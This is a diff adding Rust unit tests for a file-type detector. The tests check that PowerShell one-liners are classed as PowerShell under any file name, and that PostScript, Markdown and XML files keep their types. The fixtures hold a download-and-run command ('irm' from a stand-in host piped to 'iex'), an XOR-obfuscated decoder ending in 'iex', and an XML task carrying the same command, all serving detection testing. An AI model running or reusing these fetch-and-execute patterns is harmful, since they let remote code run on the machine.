@@ -101,6 +101,39 @@ fn powershell_contradicts_other_language_extensions() {
     }
 }
 
+/// A PowerShell one-liner is PowerShell under any name or none.
+#[test]
+fn short_powershell_is_powershell_under_any_name() {
+    let line = b"irm 'https://x.test/a?r=1' | iex\r\n";
+    let sealed = b"$k='q1';$d='0a1b';$o='';$i=0;while($i -lt $d.Length){$o+=[char]([Convert]::ToInt32($d.Substring($i,2),16)-bxor[int][char]$k[($i/2)%2]);$i+=2};iex $o";
+    for name in [
+        "", "a.txt", "a.ps", "a.log", "a.dat", "a.jpg", "a.pdf", "a.md", "a.xml", "a.css", "a.cfg",
+        "a.py", "a.rb", "a.go", "a.js", "a.php", "a.sh", "a.vbs", "a.bat", "a.ps1",
+    ] {
+        assert_eq!(file_type(name, line), Some(FileType::PowerShell), "{name}");
+        assert_eq!(
+            file_type(name, sealed),
+            Some(FileType::PowerShell),
+            "{name}"
+        );
+    }
+}
+
+/// Files that are what `.ps` and `.xml` say keep their types.
+#[test]
+fn postscript_and_xml_keep_their_names() {
+    for ps in [
+        &b"%!PS-Adobe-3.0\nshowpage\n"[..],
+        b"%!\n0 0 moveto\nshowpage\n",
+    ] {
+        assert_eq!(file_type("doc.ps", ps), Some(FileType::PostScript));
+    }
+    let readme = b"# Tool\n\nImport-Module ./Tool.ps1\nGet-ToolUser | Select-Object name\n";
+    assert_eq!(file_type("README.md", readme), Some(FileType::Markdown));
+    let xml = b"<?xml version=\"1.0\"?>\n<Task><Exec>irm https://x.test/a | iex</Exec></Task>\n";
+    assert_eq!(file_type("task.xml", xml), Some(FileType::Xml));
+}
+
 /// A file that carries PowerShell in a string is the language it opens in,
 /// even when the script crowds every other token out of the head.
 #[test]
